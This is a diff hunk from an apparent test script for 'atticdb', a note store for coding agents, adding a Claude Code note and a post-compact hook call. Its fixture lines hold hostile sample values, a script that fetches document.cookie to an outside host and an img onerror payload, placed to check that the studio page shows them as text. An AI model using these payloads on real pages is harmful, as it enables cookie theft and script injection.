@@ -66,6 +66,11 @@ note copilot atticdb@feat/studio "Studio plan: 2 read routes, a loopback bridge,
 fact copilot repo/atticdb/decisions/studio "atticdb studio is a read-only page on loopback. The tenant token stays in the bridge, never in the browser."
 note copilot atticdb "Opened #89: test socket paths overflow sun_path on macOS. Default root moves under /tmp."
 
+# Claude Code: a note from its MCP tool, then a compaction summary from its PostCompact hook.
+note claude-code atticdb "Pause switches: the server refuses a paused app's writes. Studio shows each app's saves."
+printf '{"cwd": "%s/atticdb", "trigger": "auto", "session_id": "s1", "compact_summary": "Planned the Apps screen and the pause route."}' "$dir" |
+  HOME="$dir" XDG_DATA_HOME= ATTICDB_HOME= "$bin" hook post-compact --harness claude-code
+
 # Hostile values. The studio must show them as text and send nothing off 127.0.0.1.
 note copilot '../x#y?z%' 'Pasted from a web page: <script>fetch("https://example.com/?c="+document.cookie)</script> <b>bold?</b>'
 fact copilot 'repo/atticdb/<img src=x onerror=alert(1)>' 'A key with markup in it. It must show as text.'
